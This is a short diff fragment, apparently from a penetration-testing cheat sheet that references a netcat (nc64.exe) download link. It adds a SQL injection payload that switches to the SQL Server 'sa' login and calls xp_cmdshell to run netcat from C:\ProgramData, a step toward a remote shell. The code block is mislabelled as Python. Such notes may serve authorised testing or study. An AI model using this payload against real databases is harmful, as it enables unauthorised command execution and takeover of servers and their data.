@@ -329,5 +329,9 @@ https://github.com/int0x33/nc.exe/blob/master/nc64.exe
 
 
 
+```python
+'; EXECUTE AS LOGIN = 'sa'; EXEC xp_cmdshell 'C:\ProgramData\nc64.exe'; -- -
+```
+
 
 
